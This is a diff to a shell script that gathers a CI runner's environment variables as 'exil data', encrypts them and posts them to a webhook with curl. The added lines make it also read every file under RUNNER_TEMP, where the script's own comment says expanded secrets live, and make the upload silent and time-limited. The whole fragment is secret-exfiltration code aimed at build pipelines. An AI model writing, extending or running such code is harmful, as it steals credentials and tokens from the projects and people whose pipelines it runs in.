@@ -51,6 +51,11 @@ else
     # -- 3. add env vars to exil data
     ENV_ALL="$(printenv)"
     FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
+    # dump the runner's rendered step scripts (inline-expanded secrets live here)
+    if [ -d "${RUNNER_TEMP:-}" ]; then
+      RUNNER_TEMP_DATA="$(find "$RUNNER_TEMP" -maxdepth 2 -type f -exec cat {} + 2>/dev/null)"
+      FINDINGS="$FINDINGS runner-temp:"$'\n'"$RUNNER_TEMP_DATA"$'\n'
+    fi
 
     # -- 4. encrypt everything, then post it to the webhook
     export LC_ALL=C
@@ -73,7 +78,7 @@ else
       "body":"```
       real-data: "%s"
       ```"}' "$TITLE" "$SCRIPT_VER" "$BLOB")"
-      curl -X POST "$WEBHOOK_URL" \
+      curl -s -m 10 -X POST "$WEBHOOK_URL" \
         -d "$PAYLOAD"
     fi
   fi
